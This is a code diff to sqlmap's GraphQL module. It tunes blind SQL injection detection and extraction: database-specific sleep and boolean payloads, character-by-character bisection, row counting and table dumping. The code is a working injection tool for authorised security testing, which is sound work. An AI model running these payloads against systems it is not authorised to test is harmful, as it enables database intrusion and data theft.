@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -14,6 +14,7 @@ from collections import OrderedDict
 
 from lib.core.common import beep
 from lib.core.common import randomStr
+from lib.core.compat import RecursionError
 from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import kb
@@ -32,9 +33,14 @@ from lib.request.connect import Connect as Request
 from lib.utils.nonsql import blockedStatus
 from lib.utils.nonsql import decide as _decide
 from lib.utils.nonsql import Decision as _Decision
+from lib.utils.nonsql import evaluated
 from lib.utils.nonsql import InconclusiveError
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportRecords
+from lib.utils.nonsql import reportText
 from lib.utils.nonsql import resolveBit
+from lib.utils.nonsql import storeFinding
+from lib.utils.nonsql import twinOperands
 from lib.utils.xrange import xrange
 from thirdparty.six import unichr as _unichr
 
@@ -199,7 +205,7 @@ def _pgsqlRow(columns, table, offset):
 
 
 def _mssqlRow(columns, table, offset):
-    body = ("+'%s'+" % COL_SEP).join("COALESCE(CAST(%s AS VARCHAR(MAX)),'NULL')" % _identBracket(_) for _ in columns)
+    body = ("+'%s'+" % COL_SEP).join("COALESCE(CAST(%s AS NVARCHAR(MAX)),'NULL')" % _identBracket(_) for _ in columns)
     return "(SELECT %s FROM %s ORDER BY 1 OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY)" % (body, _mssqlFrom(table), offset)
 
 
@@ -260,7 +266,7 @@ DIALECTS = OrderedDict((
         fingerprint="(SELECT version()) LIKE 'PostgreSQL%'",
         length=lambda expr: "LENGTH((%s))" % expr,
         ordinal=lambda expr, pos: "ASCII(SUBSTRING((%s),%d,1))" % (expr, pos),
-        delay=lambda cond, secs: "(CASE WHEN (%s) THEN (SELECT 1 FROM pg_sleep(%d)) ELSE 0 END)" % (cond, secs),
+        delay=lambda cond, secs: "(CASE WHEN (%s) THEN (SELECT 1 FROM pg_sleep(%d)) ELSE 0 END)=1" % (cond, secs),    # Note: OR requires a boolean operand
         banner="version()",
         currentUser="CURRENT_USER",
         currentDb="CURRENT_DATABASE()",
@@ -275,8 +281,8 @@ DIALECTS = OrderedDict((
     ("MySQL", Dialect(
         fingerprint="@@VERSION_COMMENT IS NOT NULL",
         length=lambda expr: "CHAR_LENGTH((%s))" % expr,
-        ordinal=lambda expr, pos: "ASCII(SUBSTRING((%s),%d,1))" % (expr, pos),
-        delay=lambda cond, secs: "IF((%s),SLEEP(%d),0)" % (cond, secs),
+        ordinal=lambda expr, pos: "ORD(CONVERT(SUBSTRING((%s),%d,1) USING ucs2))" % (expr, pos),   # ASCII() returns only the leading byte of non-ASCII
+        delay=lambda cond, secs: "(SELECT 1 FROM (SELECT(IF((%s),SLEEP(%d),0)))x)" % (cond, secs),  # Note: derived table is evaluated only once (instead of once per row)
         banner="VERSION()",
         currentUser="CURRENT_USER()",
         currentDb="DATABASE()",
@@ -364,9 +370,6 @@ def _gqlSend(endpoint, query, variables=None, errorBody=False):
     if variables:
         body["variables"] = variables
 
-    if conf.delay:
-        time.sleep(conf.delay)
-
     if conf.verbose >= 3:
         logger.log(CUSTOM_LOGGING.PAYLOAD, query[:200])
 
@@ -393,7 +396,7 @@ def _parseJSON(page):
         return None
     try:
         return json.loads(page)
-    except (ValueError, TypeError):
+    except (ValueError, TypeError, RecursionError):
         return None
 
 
@@ -644,6 +647,8 @@ def _extractSlots(schema):
             nested = {}
             if returnObj and returnObj.get("kind") == "OBJECT":
                 for rf in (returnObj.get("fields") or []):
+                    if _requiresArgs(rf):
+                        continue
                     rfChain = _unwrapType(rf.get("type", {}))
                     rfName = _leafName(rfChain)
                     rfObj = typeByName.get(rfName) if rfName else None
@@ -749,12 +754,19 @@ def _inputSlots(op, rootName, fieldName, allArgs, argName, typeObj,
                         returnKind, returnType, returnSel, typeByName, slots, _depth + 1, _seen)
 
 
+def _requiresArgs(field):
+    # Field having a required argument can't be selected on its own (i.e. whole document would be rejected)
+    return any((_.get("type") or {}).get("kind") == "NON_NULL" and _.get("defaultValue") is None for _ in (field.get("args") or []))
+
+
 def _scalarFields(objType, typeByName, depth=0):
     # Return scalar/leaf field names reachable from `objType` (for selection set)
     if not objType or depth > 3:
         return []
     names = []
     for fld in (objType.get("fields") or []):
+        if _requiresArgs(fld):
+            continue
         fType = typeByName.get(_leafName(_unwrapType(fld.get("type", {}))))
         if not fType or fType.get("kind") in ("SCALAR", "ENUM"):
             names.append(fld["name"])
@@ -1022,6 +1034,19 @@ def _detectBoolean(slot, endpoint):
     # false positive; a reproducibility guard (like the other non-SQL engines' _boolean)
     # rejects it, since a jittery page also fails to reproduce against itself.
     if _ratio(trueVal, trueVal2) >= (1.0 - _MIN_RATIO_DIFF) and _ratio(trueVal, falseVal) < (1.0 - _MIN_RATIO_DIFF):
+        def value(comparison):
+            page, _ = _gqlSend(endpoint, _buildQuery(slot, "%s' OR '%s'>'%s" % ((SENTINEL,) + comparison)))
+            return None if page is None or _hasErrors(page) else _slotValue(page)
+
+        def twin():
+            first, second = twinOperands()
+            return value((first, second)), value((second, first))
+
+        # a resolver returning something made of its argument (e.g. "Hello <name>", slug, length) also
+        # diverges on two different payloads, hence the comparisons of the very same characters
+        if not evaluated(trueVal, falseVal, twin, lambda _: False):
+            return None, None, None
+
         return "boolean-based blind (string)", truePage, _SQL_BOOLEAN_TRUE
 
     return None, None, None
@@ -1055,7 +1080,7 @@ def _detectTime(slot, endpoint):
 
     def slow(query):                                # a CONFIRMED slow, USABLE response
         dt, usable = elapsed(query)
-        return usable and dt > cutoff
+        return usable and dt > cutoff and dt >= delay * 0.95     # Note: delay itself lasts for (at least) conf.timeSec
 
     for dbms, dialect in DIALECTS.items():
         if not dialect.delay:
@@ -1070,8 +1095,11 @@ def _detectTime(slot, endpoint):
         # positive and can pin the wrong dialect; requiring the delay to track the condition rules both
         # out. A blocked slow response is rejected by `slow()` (usable gate).
         controlQuery = _buildQuery(slot, "%s' OR %s-- " % (SENTINEL, dialect.delay("1=2", delay)))
-        controlDt, controlUsable = elapsed(controlQuery) if controlQuery else (0, True)
-        if slow(sleepQuery) and (controlQuery is None or (controlUsable and controlDt <= cutoff)):
+        for _ in xrange(3):                         # Note: interleaved, because of occasionally slow servers
+            controlDt, controlUsable = elapsed(controlQuery)
+            if not (controlUsable and controlDt <= cutoff and slow(sleepQuery)):
+                break
+        else:
             return "time-based blind", cutoff, dbms, sleepValue
 
     return None, None, None, None
@@ -1110,7 +1138,7 @@ def _makeOracle(slot, endpoint, dbmsHint=None, threshold=None):
             return time.time() - start
 
         def truth(condition):
-            margin = max(0.5, conf.timeSec * 0.25)      # ambiguity band around the threshold
+            margin = conf.timeSec * 0.25                # ambiguity band around the threshold
             for _attempt in range(3):
                 dt = _elapsed(condition)
                 if dt is None:
@@ -1221,9 +1249,8 @@ def _inferChar(truth, dialect, expr, pos):
     """Recover one character's codepoint by bisection: the printable-ASCII range first
     (fast, ~log2(95) probes), widening to the full Unicode range only when the codepoint
     proves to be above it - so non-ASCII/UTF-8 data is recovered rather than silently
-    mangled into a wrong printable char. Control bytes below CHAR_MIN surface as '?'.
-    (MySQL's ASCII() yields the leading byte of a multibyte char, not its codepoint - a
-    documented limitation; the codepoint-returning dialects recover exactly.)"""
+    mangled into a wrong printable char. Control bytes below CHAR_MIN surface as '?'
+    (as well as characters outside of the BMP in case of MySQL)."""
 
     ordExpr = dialect.ordinal(expr, pos)
     if not truth("%s>=%d" % (ordExpr, CHAR_MIN)):
@@ -1263,13 +1290,13 @@ def _inferExpr(truth, dialect, expr, maxLen=MAX_LENGTH):
         length = low
 
         if length >= maxLen:
-            logger.warning("value length hit the %d-char cap; the recovered value may be truncated" % maxLen)
+            logger.warning("value length reached the limit of %d characters, so the recovered value might be truncated" % maxLen)
 
         value = ""
         for pos in xrange(1, length + 1):
             value += _inferChar(truth, dialect, expr, pos)
     except InconclusiveError:
-        logger.warning("GraphQL blind extraction aborted for a value (oracle inconclusive after retries)")
+        logger.warning("GraphQL blind extraction aborted for a value (responses still inconclusive after retries)")
         return None
     return value
 
@@ -1323,7 +1350,7 @@ def _inferExprBatched(truthBatch, truth, dialect, expr, maxLen=MAX_LENGTH):
                 value += _unichr(code) if CHAR_MIN <= code <= CHAR_MAX else "?"
     except InconclusiveError:
         # a failed/ambiguous batch must abort the value, not silently yield a run of false bits
-        logger.warning("GraphQL batched extraction aborted for a value (oracle inconclusive)")
+        logger.warning("GraphQL batched extraction aborted for a value (inconclusive responses)")
         return None
     return value
 
@@ -1345,16 +1372,17 @@ def _inferCount(infer, expr, label):
     # Recover a COUNT(*). Distinguish an INCONCLUSIVE oracle (`infer` returns None) from a genuine
     # numeric answer: an inconclusive count must NOT collapse to 0 (which would present an unavailable
     # catalog/table as a confirmed-empty one). Returns an int, or None when the count is unknown.
-    raw = infer("(SELECT COUNT(*) %s)" % expr)
+    # Note: PostgreSQL and Microsoft SQL Server refuse string functions (e.g. SUBSTRING) on a number
+    raw = infer("(SELECT CAST(COUNT(*) AS CHAR(10)) %s)" % expr)
     if raw is None:
-        logger.warning("%s count is inconclusive (oracle unavailable); result may be incomplete" % label)
+        logger.warning("%s count is inconclusive, so the result might be incomplete" % label)
         return None
     raw = raw.strip()
     if raw.isdigit():
         return int(raw)
     # a NON-NUMERIC / corrupted count is UNKNOWN, not a confirmed empty catalog/table -> None (partial),
     # never 0 (which would present an unavailable result as "no rows")
-    logger.warning("%s count came back non-numeric (%r); treating as inconclusive, not empty" % (label, raw[:32]))
+    logger.warning("%s count is non-numeric ('%s'), so it is treated as unknown rather than zero" % (label, raw[:32]))
     return None
 
 
@@ -1377,7 +1405,7 @@ def _catList(infer, dialect, col, fromClause, label="catalog"):
     if missing:
         logger.warning("%s: %d of %d name(s) were inconclusive and omitted" % (label, missing, min(count, DUMP_MAX_ROWS)))
     if count > DUMP_MAX_ROWS:
-        logger.warning("catalog lists %d names; enumerating the first %d (DUMP_MAX_ROWS cap)" % (count, DUMP_MAX_ROWS))
+        logger.warning("catalog lists %d names, enumerating only the first %d" % (count, DUMP_MAX_ROWS))
 
     return names
 
@@ -1407,7 +1435,7 @@ def _dumpTable(infer, dialect, table):
     if missing:
         logger.warning("table '%s': %d of %d row(s) were inconclusive and omitted (result is partial)" % (table, missing, min(count, DUMP_MAX_ROWS)))
     if count > DUMP_MAX_ROWS:
-        logger.warning("table '%s' has %d rows; dumping the first %d (DUMP_MAX_ROWS cap)" % (table, count, DUMP_MAX_ROWS))
+        logger.warning("table '%s' has %d rows, dumping only the first %d" % (table, count, DUMP_MAX_ROWS))
 
     return columns, rows
 
@@ -1454,26 +1482,6 @@ def _parseRows(page, slot):
             rows = [[_cell(v.get(c)) for c in columns]]
             return (columns, rows)
     return None
-
-
-def _grid(columns, rows):
-    # Render a simple ASCII table
-    if not columns or not rows:
-        return "(empty)"
-    widths = []
-    for i, c in enumerate(columns):
-        w = len("%s" % (c,))
-        for r in rows:
-            w = max(w, len("%s" % (r[i] if i < len(r) else "",)))
-        widths.append(w)
-    sep = "+-" + "-+-".join("-" * w for w in widths) + "-+"
-    header = "| " + " | ".join(("%s" % (c,)).ljust(w) for c, w in zip(columns, widths)) + " |"
-    lines = [sep, header, sep]
-    for row in rows:
-        lines.append("| " + " | ".join(("%s" % (row[i] if i < len(row) else "",)).ljust(w)
-                                        for i, w in enumerate(widths)) + " |")
-    lines.append(sep)
-    return "\n".join(lines)
 
 
 def _renderTypeStr(chain):
@@ -1526,8 +1534,7 @@ def _dumpSchema(schema, endpoint):
                 rows.append([kind, name + rootTag, fName, typeStr, "", "", ""])
 
     if rows:
-        conf.dumper.singleString("GraphQL schema (%s):\n%s" % (endpoint,
-            _grid(["Kind", "Type", "Field", "Return", "Argument", "ArgType", "Strategy"], rows)))
+        reportRecords("GraphQL schema (%s)" % endpoint, "Schema", ["Kind", "Type", "Field", "Return", "Argument", "ArgType", "Strategy"], rows)
 
 
 # --- Orchestration ----------------------------------------------------------
@@ -1560,23 +1567,23 @@ def _testSlot(slot, endpoint):
             _k, oracleType, templatePage, winningPayload = _boolean()
             if oracleType:
                 kind = "boolean"
-                logger.info("boolean-based oracle confirmed (%s)" % oracleType)
+                logger.info("boolean-based blind injection confirmed (%s)" % oracleType)
                 break
         elif step == "error":
             _k, errorType, _tp, winningPayload, detail = _error()
             if errorType:
                 kind, oracleType = "error", errorType
-                logger.info("error-based oracle confirmed")
+                logger.info("error-based injection confirmed")
                 break
         else:
             _k, oracleType, _tp, winningPayload, threshold, dbmsHint = _time()
             if oracleType:
                 kind = "time"
-                logger.info("time-based oracle confirmed (back-end '%s', threshold %.1fs)" % (dbmsHint, threshold))
+                logger.info("time-based blind injection confirmed (back-end: '%s', delay threshold: %.1fs)" % (dbmsHint, threshold))
                 break
 
     if not kind:
-        logger.info("no oracle confirmed for this slot")
+        logger.info("no injection confirmed for this argument")
         return None, None, None
 
     # GraphQL is the TRANSPORT, not the vulnerability class. The oracle here is a blind SQL (or, for
@@ -1595,6 +1602,7 @@ def _testSlot(slot, endpoint):
     report = ("---\nParameter: %s (%s)\n    Type: %s\n    Title: %s\n    Transport: GraphQL\n%s"
               "    Payload: %s\n---") % (location, slot.strategy, vulnClass, title, impactLine, _escapeGraphQLString(payload))
     conf.dumper.singleString(report)
+    storeFinding(location, None, vulnClass, title, payload, "GraphQL")
     if conf.beep:
         beep()
 
@@ -1604,8 +1612,7 @@ def _testSlot(slot, endpoint):
         if rows:
             columns, dataRows = rows
             logger.info("in-band data exposure: %d record(s)" % len(dataRows))
-            conf.dumper.singleString("GraphQL in-band data for %s.%s(%s:):\n%s" % (
-                slot.parentType, slot.fieldName, slot.targetArg, _grid(columns, dataRows)))
+            reportRecords("GraphQL in-band data for %s" % location, "%s.%s" % (slot.parentType, slot.fieldName), columns, dataRows)
 
     if kind in ("boolean", "time"):
         truth, truthBatch = _makeOracle(slot, endpoint, dbmsHint, threshold)
@@ -1624,12 +1631,12 @@ def _enumerate(oracle):
 
     dbms = dbmsHint or _fingerprint(truth)
     if not dbms:
-        logger.warning("could not fingerprint the back-end DBMS through the GraphQL oracle")
+        logger.warning("could not fingerprint the back-end DBMS through the GraphQL injection")
         return
 
     dialect = DIALECTS[dbms]
     logger.info("back-end DBMS: '%s'" % dbms)
-    conf.dumper.singleString("GraphQL back-end DBMS: %s" % dbms)
+    reportText("GraphQL back-end DBMS: ", "DBMS", dbms, "info")
 
     infer = _inferrer(truth, truthBatch, dialect)
 
@@ -1641,16 +1648,15 @@ def _enumerate(oracle):
         value = infer(expr)
         if value:
             logger.info("%s: '%s'" % (label, value))
-            conf.dumper.singleString("GraphQL %s: %s" % (label, value))
+            reportText("GraphQL %s: " % label, label, value, "info")
 
     tables = _catList(infer, dialect, dialect.tableCol, dialect.tableFrom)
     if not tables:
-        logger.warning("no tables recovered through the oracle")
+        logger.warning("no tables could be retrieved")
         return
 
-    logger.info("fetching tables")
-    conf.dumper.singleString("GraphQL database tables [%d]:\n%s" % (
-        len(tables), _grid(["table"], [[_] for _ in tables])))
+    logger.info("retrieved database tables")
+    reportRecords("GraphQL database tables [%d]" % len(tables), "Tables", ["table"], [[_] for _ in tables])
 
     # Note: honoring -T (as in case of regular SQL enumeration)
     if conf.tbl:
@@ -1688,8 +1694,7 @@ def _enumerate(oracle):
             finally:
                 kb.data.dumpedTable = oldDumpedTable
 
-        conf.dumper.singleString("GraphQL dump of table '%s' [%d]:\n%s" % (
-            table, len(rows), _grid(columns, rows)))
+        reportRecords("GraphQL dump of table '%s' [%d]" % (table, len(rows)), table, columns, rows)
 
 
 def graphqlScan():
@@ -1744,7 +1749,7 @@ def graphqlScan():
         logger.info("introspection returned %d types" % len(types))
         slots = _extractSlots(schema)
         if not slots:
-            logger.warning("no injectable argument slots found in the schema")
+            logger.warning("no testable arguments found in the schema")
             _dumpSchema(schema, endpoint)
             return
     else:
@@ -1758,7 +1763,7 @@ def graphqlScan():
     querySlots = [_ for _ in slots if _.operation == "query"]
     mutationSlots = [_ for _ in slots if _.operation == "mutation"]
 
-    logger.info("enumerated %d injectable argument slot(s): %d query, %d mutation" % (
+    logger.info("found %d candidate argument(s): %d query, %d mutation" % (
         len(slots), len(querySlots), len(mutationSlots)))
 
     # 4. Schema dump (before detection -- matches regular sqlmap table/column
@@ -1772,7 +1777,7 @@ def graphqlScan():
     found = False
 
     for slot in querySlots:
-        logger.info("testing slot %s.%s(%s:) [%s]" % (
+        logger.info("testing argument %s.%s(%s:) [%s]" % (
             slot.parentType, slot.fieldName, slot.targetArg, slot.strategy))
 
         oracleType, slotOracle, _ = _testSlot(slot, endpoint)
@@ -1780,7 +1785,7 @@ def graphqlScan():
             found = True
         if slotOracle and not oracle:
             oracle = slotOracle
-            logger.info("retaining %s.%s(%s:) as the blind-SQLi oracle for back-end enumeration" % (
+            logger.info("using %s.%s(%s:) for further enumeration" % (
                 slot.parentType, slot.fieldName, slot.targetArg))
 
     # 5b. Mutation slots are tested AUTOMATICALLY - but only when the (safer) query slots yielded no
@@ -1790,10 +1795,10 @@ def graphqlScan():
     # in the lookup before any persistence. Impact is classified and reported per vector. As soon as a
     # mutation oracle is retained the loop stops, to minimise further writes.
     if mutationSlots and not oracle:
-        logger.info("no query-slot oracle; automatically testing %d mutation slot(s) (read-like ranked first)" % len(mutationSlots))
+        logger.info("no injectable query argument found, testing %d mutation argument(s) (read-like ones first)" % len(mutationSlots))
         for slot in _rankMutations(mutationSlots):
             impact = _mutationImpact(slot.fieldName)
-            logger.info("testing mutation slot %s.%s(%s:) [%s, impact: %s]" % (
+            logger.info("testing mutation argument %s.%s(%s:) [%s, impact: %s]" % (
                 slot.parentType, slot.fieldName, slot.targetArg, slot.strategy, impact))
             oracleType, slotOracle, _ = _testSlot(slot, endpoint)
             if oracleType:
@@ -1810,13 +1815,11 @@ def graphqlScan():
                 # exploitation automatic without silently committing many writes.
                 if impact == "read-like" or _dryRunVerified(slot, endpoint):
                     oracle = slotOracle
-                    logger.info("retaining %s mutation %s.%s(%s:) as the enumeration oracle; stopping further mutation probes" % (
+                    logger.info("using %s mutation %s.%s(%s:) for further enumeration" % (
                         impact, slot.parentType, slot.fieldName, slot.targetArg))
                     break
-                logger.warning("mutation %s.%s(%s:) is injectable but is WRITE-LIKE/UNKNOWN with unverified "
-                               "non-persistence; reporting it WITHOUT driving bulk blind enumeration through it "
-                               "(that would execute the write resolver many times). Re-target a read-like vector, "
-                               "or expose a verified dry-run/rollback argument, to auto-enumerate through it." % (
+                logger.warning("mutation %s.%s(%s:) is injectable but might modify data, so it will not be used "
+                               "for enumeration (each request would run the mutation)" % (
                                    slot.parentType, slot.fieldName, slot.targetArg))
 
     # 6. Back-end enumeration through the retained oracle
@@ -1824,6 +1827,6 @@ def graphqlScan():
         _enumerate(oracle)
 
     if not found:
-        logger.warning("no injectable slots found. The schema is shown above")
+        logger.warning("no injectable arguments found%s" % (". The schema is shown above" if schema else ""))
 
     logger.info("GraphQL scan complete")
